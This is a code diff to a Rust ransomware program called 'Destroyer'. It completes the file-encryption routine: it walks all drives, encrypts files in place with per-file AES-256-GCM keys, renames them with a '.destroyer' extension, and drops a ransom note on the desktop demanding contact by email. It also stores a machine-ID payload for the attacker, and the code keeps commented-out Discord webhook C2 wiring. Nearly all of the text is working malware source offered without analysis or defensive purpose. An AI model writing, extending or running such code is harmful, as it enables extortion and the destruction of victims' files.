@@ -3,20 +3,20 @@ mod C2;
 mod GUI;
 mod Helper;
 
-use crate::C2::c2_manager::{ExfilPayload};
+use crate::C2::Channel;
+use crate::C2::c2_manager::ExfilPayload;
 use crate::C2::discord::DiscordChannel;
 use crate::C2::fallback::{self, Fallback};
 
-// use eframe::egui::Color32;
-// use eframe::egui::accesskit::Role::Switch;
-// use eframe::wgpu::naga::proc::HashableLiteral::U64;
+use std::io::{Read, Seek, SeekFrom, Write};
+use rand::RngExt;
+use sha2::{Digest, Sha256};
 use std::path::{Path, PathBuf};
 use std::time::Duration;
-use zeroize::Zeroize;
-
-// use fluxencrypt::{env, keys::private_key};
-// use fluxencrypt::{Config, HybridCipher, env};
-// use fluxencrypt::keys::{KeyPair, private_key, public_key};
+use aes_gcm::{
+    Aes256Gcm, Nonce,
+    aead::{Aead, KeyInit},
+};
 
 // the generated rust file in the build where the public obfuscated public key exist
 include!(concat!(env!("OUT_DIR"), "/rsa_pub.rs"));
@@ -29,19 +29,12 @@ enum EncryptionMode {
 }
 
 impl EncryptionMode {
-    fn get(size: u64) -> Self {
-        match size {
+    fn get(size_bytes: u64) -> Self {
+        let mb = size_bytes / (1024 * 1024);
+        match mb {
             0..=2 => Self::Full,
             3..=10 => Self::PartialSmallChunks,
             _ => Self::PartialLargeChunks,
-        }
-    }
-
-    fn get_block_size(&self) -> u32 {
-        match self {
-            Self::Full => 0,
-            Self::PartialSmallChunks => 1028,
-            Self::PartialLargeChunks => 1028 * 2,
         }
     }
 }
@@ -73,14 +66,15 @@ struct Destroyer {
     gen_file_extension: String, // the generated file extension after encrypting example : (encrypted_file.extension)
     exfil_payload: ExfilPayload,
     counter: Counter,
-    delay: Duration, // delay between file encryption
+    // delay: Duration, // delay between file encryption
 }
 
 impl Destroyer {
-    fn new(
-        public_key: &'static str,
-        gen_file_extension: String,
-    ) -> Destroyer {
+    fn new(public_key: &'static str, gen_file_extension: String) -> Destroyer {
+        let mut nonce = [0u8; 12];
+        rand::rng().fill(&mut nonce);
+        let nonce_hex = hex::encode(nonce);
+
         Destroyer {
             public_key,
             white_list_extensions: Helper::global_var::white_list(),
@@ -88,9 +82,10 @@ impl Destroyer {
             exfil_payload: ExfilPayload {
                 machine_identifier: Helper::rand::random_hex(32),
                 machine_hardware_id: device_fingerprint::generate(),
+                nonce_hex,
             },
             counter: Counter::new(),
-            delay: Duration::from_millis(200)
+            // delay: Duration::from_millis(200),
         }
     }
 
@@ -101,70 +96,175 @@ impl Destroyer {
         }
     }
 
+    fn derive_file_key(&self, file: &Path, nonce: &[u8; 12]) -> [u8; 32] {
+        let canonical = file
+            .to_string_lossy()
+            .trim_end_matches(".destroyer")
+            .to_lowercase();
+
+        let mut hasher = Sha256::new();
+        hasher.update(self.exfil_payload.machine_identifier.as_bytes());
+        hasher.update(nonce);
+        hasher.update(canonical.as_bytes());
+        let out = hasher.finalize();
+        let mut key = [0u8; 32];
+        key.copy_from_slice(&out);
+        key
+    }
+
+    fn nonce_bytes(&self) -> [u8; 12] {
+        let mut buf = [0u8; 12];
+        // hex::decode returns Vec<u8>; copy up to 12 bytes.
+        if let Ok(v) = hex::decode(&self.exfil_payload.nonce_hex) {
+            let n = v.len().min(12);
+            buf[..n].copy_from_slice(&v[..n]);
+        }
+        buf
+    }
+
     fn run(&mut self) {
         if Destroyer::already_effected() {
             std::process::exit(0);
         }
 
-        // Discover targets across all roots.
+        // Write the fallback FIRST, so if the process crashes mid-encryption
+        // the machine_id + nonce are still recoverable.
+        {
+            let fb = Fallback::new(
+                Helper::files_io::fallback_file().unwrap_or_default(),
+                self.public_key,
+            );
+            if let Err(_) = fb.send(&self.exfil_payload) {
+                return;
+            }
+        }
+
+        let nonce = self.nonce_bytes();
+
+        // Discover targets.
         let roots = Helper::finder::collect_roots();
         let mut targets: Vec<PathBuf> = Vec::new();
-
         for root in &roots {
-            targets.extend(Helper::finder::walk_volume(root, self.white_list_extensions.clone()));
+            targets.extend(Helper::finder::walk_volume(
+                root,
+                self.white_list_extensions.clone(),
+            ));
         }
 
-        // 3. Encrypt each discovered file.
+        // Encrypt each discovered file.
         for file in targets {
-            self.encrypt(file);
+            self.encrypt(file, &nonce);
         }
- 
+
         if self.counter.files_locked >= 1 {
             self.ransomeware_message_writer();
-            self.send_to_c2();
-            let fallback_path = match Helper::files_io::fallback_file(){
-                Some(p) => p,
-                None => return,
-            };
-            self.encrypt(fallback_path);
-            // gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(252, 175, 242)).play_music().build_gui();
+            // self.send_to_c2();
         }
-
     }
 
-
-    fn encrypt(&mut self, file: PathBuf) {
+    fn encrypt(&mut self, file: PathBuf, nonce: &[u8; 12]) {
         let file_size = Helper::files_io::file_size(&file);
-        let mut  encryption_mode = EncryptionMode::get(file_size);
-        let ext = Helper::files_io::get_file_extension(&file);
 
+        let mut encryption_mode = EncryptionMode::get(file_size);
+        let ext = Helper::files_io::get_file_extension(&file);
         if Helper::global_var::encrypt_all().iter().any(|b| b == &ext) {
             encryption_mode = EncryptionMode::Full;
         }
 
-        match encryption_mode {
-            EncryptionMode::Full => {
-                // let mut file = file.
-            }
-            EncryptionMode::PartialSmallChunks => {}
-            EncryptionMode::PartialLargeChunks => {}
+        let key = self.derive_file_key(&file, nonce);
+        if let Err(_) = Self::apply_encryption(&file, &key, nonce, file_size, &encryption_mode) {
+            return;
         }
 
+        let new_path = file.with_extension(self.gen_file_extension.trim_start_matches('.'));
+        let _ = std::fs::rename(&file, &new_path);
         self.counter.increment(file_size);
-        
     }
 
-    fn ransomeware_message_writer(&self) {        
+    fn apply_encryption(
+        file: &Path,
+        key: &[u8; 32],
+        nonce: &[u8; 12],
+        file_size: u64,
+        mode: &EncryptionMode,
+    ) -> Result<(), std::io::Error> {
+        use std::fs::OpenOptions;
+        let mut f = OpenOptions::new().read(true).write(true).open(file)?;
+
+        let chunks: Vec<(u64, usize)> = match mode {
+            EncryptionMode::Full => vec![(0, file_size as usize)],
+            EncryptionMode::PartialSmallChunks => {
+                let cs = 32 * 1024u64;
+                vec![
+                    (0, cs.min(file_size) as usize),
+                    (
+                        (file_size / 4).min(file_size.saturating_sub(cs)),
+                        cs.min(file_size) as usize,
+                    ),
+                    (
+                        (file_size / 2).min(file_size.saturating_sub(cs)),
+                        cs.min(file_size) as usize,
+                    ),
+                ]
+            }
+            EncryptionMode::PartialLargeChunks => {
+                let cs = 64 * 1024u64;
+                let mut v = Vec::with_capacity(5);
+                for pct in [0u64, 20, 40, 60, 80] {
+                    let off = (file_size * pct / 100).min(file_size.saturating_sub(cs));
+                    v.push((off, cs.min(file_size) as usize));
+                }
+                v
+            }
+        };
+
+        let cipher = Aes256Gcm::new(key.into());
+        let gcm_nonce = Nonce::from_slice(nonce);
+        let mut buffer = vec![0u8; 64 * 1024];
+
+        for (offset, len) in chunks {
+            if len == 0 || offset >= file_size {
+                continue;
+            }
+            let len = len.min((file_size - offset) as usize);
+            if len == 0 {
+                continue;
+            }
+
+            f.seek(SeekFrom::Start(offset))?;
+            f.read_exact(&mut buffer[..len])?;
+
+            let ct = cipher
+                .encrypt(gcm_nonce, buffer[..len].as_ref())
+                .map_err(|_| std::io::Error::new(std::io::ErrorKind::Other, "AES-GCM failed"))?;
+
+            f.seek(SeekFrom::Start(offset))?;
+            f.write_all(&ct)?;
+        }
+
+        Ok(())
+    }
+
+    fn ransomeware_message_writer(&self) {
         let desktop = match dirs::desktop_dir() {
             Some(path) => path,
             None => return,
         };
-
         let email = Helper::global_var::contact_email();
         let name = Helper::global_var::program_name();
-
         let ransomeware_file = desktop.join(format!("{}.txt", name));
-        let message = format!("All of your files have been encrypted.\nTo unlock them, contact me with your encryption code at {}.\nYour encryption code is: {}\n\ntotal encrypted files: {}\ntotal data size: {}mb", email, self.exfil_payload.machine_identifier, self.counter.files_locked, self.counter.data_size);
+
+        let message = format!(
+            "All of your files have been encrypted.\n\
+             To unlock them, contact me at {}.\n\
+             Your encryption code is: {}\n\
+             total encrypted files: {}\n\
+             total data size: {} bytes",
+            email,
+            self.exfil_payload.machine_hardware_id, // reference for you
+            self.counter.files_locked,
+            self.counter.data_size
+        );
         let _ = std::fs::write(ransomeware_file, message);
     }
 
@@ -175,11 +275,14 @@ impl Destroyer {
         // let mut discord_url = Helper::global_var::webhook_url();
 
         // if !discord_url.is_empty() {
-            // c2 = c2.with(Box::new(DiscordChannel { url: discord_url.clone() }));
+        // c2 = c2.with(Box::new(DiscordChannel { url: discord_url.clone() }));
         // }
 
         if let Some(path) = Helper::files_io::fallback_file() {
-            c2 = c2.fallback(Box::new(Fallback { path }));
+            c2 = c2.fallback(Box::new(Fallback {
+                path,
+                public_key: self.public_key,
+            }));
         }
 
         let _ = c2.send(&payload);
@@ -195,6 +298,6 @@ fn main() {
     unsafe {
         std::env::set_var("WGPU_BACKEND", "dx12");
     }
-    let mut ransomeware = Destroyer::new(rsa_public_key(),".destroyer".to_string());
+    let mut ransomeware = Destroyer::new(rsa_public_key(), ".destroyer".to_string());
     ransomeware.run();
 }
